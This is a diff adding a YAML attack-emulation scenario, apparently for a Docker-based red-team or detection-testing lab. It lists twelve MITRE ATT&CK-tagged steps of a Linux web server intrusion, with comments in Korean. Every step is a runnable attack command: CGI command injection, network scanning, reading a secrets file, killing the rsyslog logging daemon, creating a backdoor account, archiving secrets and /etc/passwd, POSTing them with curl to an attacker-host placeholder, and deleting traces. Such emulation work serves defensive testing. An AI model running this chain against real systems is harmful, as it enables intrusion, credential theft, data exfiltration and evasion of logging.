@@ -1,0 +1,131 @@
+scenario: "리눅스 웹 서버 침투 및 데이터 유출 v3.1 (비판적 검증 반영)"
+
+variables:
+  EVIL_USER: "evil_user"
+
+tests:
+# ── Phase 1: 초기 접근 ──
+
+# Step 1: 웹 서버 명령 인젝션 (T1190 — Exploit Public-Facing Application)
+# 취약 CGI 엔드포인트를 통해 피해자 시스템에서 명령 실행
+- technique: T1190
+  command: "curl -s 'http://{{VICTIM_IP}}/cgi-bin/cmd.sh?cmd=id'"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+  expected_output: "uid=\\d+\\(www-data\\)"
+
+# ── Phase 2: 정찰 ──
+
+# Step 2: 시스템 정보 수집 (T1082 — System Information Discovery)
+# v3.1: 패턴 강화 — "Linux" → "Linux.*Ubuntu" (OS 종류까지 확인)
+- technique: T1082
+  command: "uname -a && cat /etc/os-release"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "Linux.*Ubuntu"
+
+# Step 3: 네트워크 정보 수집 (T1016 — System Network Configuration Discovery)
+- technique: T1016
+  command: "ip addr show && ss -tlnp"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "10\\.10\\.0\\.3"
+
+# Step 4: 원격 호스트 탐색 (T1018 — Remote System Discovery)
+- technique: T1018
+  command: "nmap -sn {{SUBNET}} -oG - | grep 'Status: Up'"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+  expected_output: "Status: Up"
+
+# Step 5: 프로세스 목록 수집 (T1057 — Process Discovery)
+# v3.1: 패턴 강화 — "root" → ps aux 형식의 구체적 매칭
+- technique: T1057
+  command: "ps aux"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "root\\s+.*\\d+:\\d+"
+
+# ── Phase 3: 자격 증명 접근 ──
+
+# Step 6: 민감 파일 탐색 (T1552.001 — Credentials In Files)
+- technique: T1552.001
+  command: "cat /home/victim/confidential/secrets.txt"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "SECRET_API_KEY=sk-"
+
+# ── Phase 4: 방어 회피 ──
+
+# Step 7: 로깅 비활성화 (T1562.001 — Disable or Modify Tools)
+# v3.1: 멱등성 위장 제거 — rsyslog가 없으면 정직하게 FAILED
+- technique: T1562.001
+  command: "pgrep rsyslogd && pkill rsyslogd && echo 'RSYSLOG_STOPPED'"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "RSYSLOG_STOPPED"
+
+# ── Phase 5: 횡적 이동 / 파일 전송 ──
+
+# Step 8: SSH 경유 파일 전송 (T1105 — Ingress Tool Transfer)
+- technique: T1105
+  command: "sshpass -p '{{VICTIM_PASSWORD}}' scp -o StrictHostKeyChecking=no /etc/hostname {{VICTIM_USER}}@{{VICTIM_IP}}:/tmp/transferred_file && sshpass -p '{{VICTIM_PASSWORD}}' ssh -o StrictHostKeyChecking=no {{VICTIM_USER}}@{{VICTIM_IP}} 'cat /tmp/transferred_file'"
+  executor: bash
+  target: attacker
+  execution_mode: docker
+  expected_output: "attacker"
+
+# ── Phase 6: 지속성 ──
+
+# Step 9: 악성 계정 생성 (T1136.001 — Create Account: Local Account)
+# 멱등성: 이미 존재하면 삭제 후 재생성
+- technique: T1136.001
+  command: "id {{EVIL_USER}} 2>/dev/null && userdel {{EVIL_USER}}; useradd -M -N -r -s /bin/bash {{EVIL_USER}} && id {{EVIL_USER}}"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "uid=.*{{EVIL_USER}}"
+
+# ── Phase 7: 데이터 수집 및 유출 ──
+
+# Step 10: 민감 데이터 압축 (T1560.001 — Archive via Utility)
+- technique: T1560.001
+  command: "mkdir -p {{LOOT_DIR}} && zip -j {{LOOT_DIR}}/loot.zip /home/victim/confidential/secrets.txt /etc/passwd && ls -la {{LOOT_DIR}}/loot.zip"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "loot\\.zip"
+
+# Step 10.5 (v3.1 추가): archive 내용 검증 (검증→삭제 순서 수정)
+- technique: T1560.001
+  command: "unzip -l {{LOOT_DIR}}/loot.zip"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "secrets\\.txt"
+
+# Step 11: C2 서버로 데이터 유출 (T1041 — Exfiltration Over C2 Channel)
+- technique: T1041
+  command: "curl -s -X POST --data-binary @{{LOOT_DIR}}/loot.zip http://{{ATTACKER_IP}}:{{ATTACKER_HTTP_PORT}}/exfil"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "received"
+
+# ── Phase 8: 흔적 삭제 ──
+
+# Step 12: 파일 및 계정 삭제 (T1070.004 — Indicator Removal: File Deletion)
+# v3.1: evil_user 삭제 추가 (불완전 흔적 제거 수정)
+- technique: T1070.004
+  command: "userdel {{EVIL_USER}} 2>/dev/null; rm -f /tmp/transferred_file {{LOOT_DIR}}/loot.zip && test ! -f /tmp/transferred_file && test ! -f {{LOOT_DIR}}/loot.zip && echo 'TRACES_REMOVED'"
+  executor: bash
+  target: victim
+  execution_mode: docker
+  expected_output: "TRACES_REMOVED"
